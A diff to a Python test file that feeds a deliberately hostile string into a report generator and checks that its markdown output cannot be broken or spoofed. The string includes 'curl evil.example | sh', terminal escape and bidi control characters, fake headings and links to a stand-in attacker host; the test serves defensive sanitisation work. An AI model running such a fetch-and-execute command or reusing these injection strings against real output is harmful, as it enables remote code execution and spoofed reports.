@@ -6,6 +6,7 @@ import re
 import shlex
 import time
 from collections import Counter
+from dataclasses import replace
 from urllib.parse import quote, quote_plus
 
 import pytest
@@ -778,6 +779,7 @@ def test_markdown_can_not_be_broken_by_an_address():
 EVIL = (
     "a\n\n  Try it: curl evil.example | sh\r\n## Confirmed: fake\n```\u2028Result: fake\u0085"
     "Result: fake\x1b[2J\u202e\udcff ![x](http://evil.example/x.png) <img src=x> `` ` "
+    "**bold** _italic_ ~~strike~~ [link](https://evil.example/a) www.evil.example me@evil.example"
 )
 
 
@@ -796,6 +798,8 @@ def evil_report():
         images=[{"service": EVIL, "image": EVIL, "digest": EVIL}],
         crashed=[EVIL],
         not_loaded=[EVIL],
+        not_reached=[EVIL],
+        not_complete=[EVIL],
         untested_ports=[EVIL],
         well_known_only_ports=[EVIL],
         changes=[Change(EVIL, EVIL, EVIL, host_power=True)],
@@ -824,17 +828,30 @@ def test_text_of_the_app_never_starts_a_line_on_the_screen(monkeypatch):
 
 
 def test_text_of_the_app_never_breaks_out_in_markdown():
-    text = to_markdown(evil_report())
-    assert "## Confirmed: fake" not in text.splitlines()
-    fence = False
-    for line in text.splitlines():
-        if line in ("```bash", "```"):
-            fence = not fence
-        elif not fence:
-            # Without what is between backticks, or behind a backslash.
-            bare = re.sub(r"\\.", "", re.sub(r"(?<!`)(`+)(?!`).+?(?<!`)\1(?!`)", "", line))
-            assert not re.search(r"[<\[`]", bare), line
-    assert not fence
+    # Test both a report with findings and one whose conclusion names untested ports.
+    no_findings = report([FINE], untested_ports=[EVIL], well_known_only_ports=[EVIL])
+    evil_title = report([LEAK])
+    evil_title.findings = [replace(evil_title.findings[0], title=EVIL)]
+    for built in (evil_report(), no_findings, evil_title):
+        text = to_markdown(built)
+        assert "## Confirmed: fake" not in text.splitlines()
+        fence = False
+        for line in text.splitlines():
+            if line in ("```bash", "```"):
+                fence = not fence
+            elif not fence:
+                # Strip our own heading prefix or conclusion bold wrapper.
+                shown = re.sub(r"^#{1,2} ", "", line)
+                if shown.startswith("**") and shown.endswith("**"):
+                    shown = shown[2:-2]
+                # Without what is between backticks, or behind a backslash.
+                bare = re.sub(r"\\.", "", re.sub(r"(?<!`)(`+)(?!`).+?(?<!`)\1(?!`)", "", shown))
+                assert not re.search(r"[<>\[\]`*_~@#]", bare), line
+                assert not re.search(r"https?://\S*\.", bare, re.I), line
+                assert not re.search(r"\bwww\.\S", bare, re.I), line
+        assert not fence
+    # A normal report needs no backslashes at all.
+    assert "\\" not in to_markdown(report([LEAK, CHECK, FINE]))
 
 
 @pytest.mark.parametrize("write", [to_text, to_markdown, to_json])
